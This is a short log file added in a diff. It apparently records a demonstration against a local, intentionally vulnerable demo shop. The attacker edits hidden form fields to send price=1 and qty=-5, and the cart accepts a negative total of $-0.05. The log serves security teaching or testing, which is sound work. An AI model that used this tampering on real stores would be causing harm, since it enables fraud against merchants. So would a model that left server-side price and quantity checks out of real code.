@@ -1,0 +1,22 @@
+# Quantity/price tampering - NAIVE (attack works)
+# POST /cart/add/1 with price=1&qty=-5 (hidden fields edited): cart accepts a negative total.
+
+---- REQUEST ----
+POST http://127.0.0.1:5001/cart/add/1
+Content-Type: application/x-www-form-urlencoded
+
+name=Wireless+Mouse&price=1&qty=-5
+
+---- RESPONSE ----
+HTTP 302 FOUND
+Location: /cart
+
+---- REQUEST ----
+GET http://127.0.0.1:5001/cart
+
+---- RESPONSE ----
+HTTP 200 OK
+Content-Type: text/html; charset=utf-8
+
+---- BODY (text) ----
+Cart Shop | Cart | Orders | Admin | Debug | signed in as guest INTENTIONALLY VULNERABLE DEMO - local use only. Cart Wireless Mouse x -5 = $-0.05 Remove Total: $-0.05 Apply coupons Checkout
